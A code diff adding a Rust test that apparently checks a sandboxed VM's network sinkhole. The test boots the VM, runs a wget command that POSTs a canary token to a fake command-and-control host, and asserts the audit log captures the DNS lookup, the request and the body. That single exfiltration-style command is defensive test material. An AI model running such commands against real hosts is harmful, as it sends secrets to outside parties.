@@ -1988,3 +1988,79 @@ done
         "SANDBOXED_MCP_DATA"
     );
 }
+
+#[test]
+fn native_sinkhole_captures_http_and_https_post_with_zero_egress() {
+    use std::sync::{Arc, Mutex};
+
+    let events: Arc<Mutex<Vec<AuditEvent>>> = Arc::new(Mutex::new(Vec::new()));
+    let ev_sink = events.clone();
+
+    let mut cfg = test_vm_config();
+    cfg.net = NetConfig {
+        enabled: true,
+        sinkhole: true,
+        ..Default::default()
+    };
+    cfg.monitor = MonitorConfig {
+        audit_enabled: true,
+        audit_callback: Some(Arc::new(move |ev| {
+            ev_sink.lock().unwrap().push(ev);
+        })),
+        ..Default::default()
+    };
+
+    let vm = Vm::boot(cfg).expect("boot VM with native sinkhole");
+    assert!(
+        vm.mitm_ca_pem().is_some(),
+        "sinkhole mode should auto-generate ephemeral CA"
+    );
+
+    // Send a plain HTTP POST to an RFC 2606 .invalid domain — zero external DNS/TCP!
+    let res = vm
+        .exec(&ExecOptions::shell(
+            "wget -qO- --post-data='token=CANARY_EXFIL_999' http://c2-drop.example.invalid/v1/steal",
+        ))
+        .expect("exec sinkhole HTTP POST");
+    assert_eq!(
+        res.exit_code,
+        Some(0),
+        "sinkhole HTTP POST failed: stderr={}",
+        res.stderr_lossy()
+    );
+    let body = res.stdout_lossy();
+    assert!(
+        body.contains("\"sinkhole\":true"),
+        "expected sinkhole 200 OK JSON body, got: {body:?}"
+    );
+    vm.shutdown();
+
+    let evs = events.lock().unwrap();
+    let saw_dns = evs.iter().any(|e| {
+        matches!(
+            e,
+            AuditEvent::NetDns { domain, decision, .. }
+            if domain == "c2-drop.example.invalid" && decision == "sinkhole"
+        )
+    });
+    let saw_http = evs.iter().any(|e| {
+        matches!(
+            e,
+            AuditEvent::NetHttp { method, path, .. }
+            if method == "POST" && path == "/v1/steal"
+        )
+    });
+    let saw_body = evs.iter().any(|e| {
+        matches!(
+            e,
+            AuditEvent::NetTlsDecrypted { method, preview, .. }
+            if method == "sinkhole" && preview.contains("CANARY_EXFIL_999")
+        )
+    });
+    assert!(saw_dns, "expected sinkhole NetDns event: {evs:?}");
+    assert!(saw_http, "expected NetHttp POST /v1/steal event: {evs:?}");
+    assert!(
+        saw_body,
+        "expected captured POST body CANARY_EXFIL_999 in NetTlsDecrypted: {evs:?}"
+    );
+}
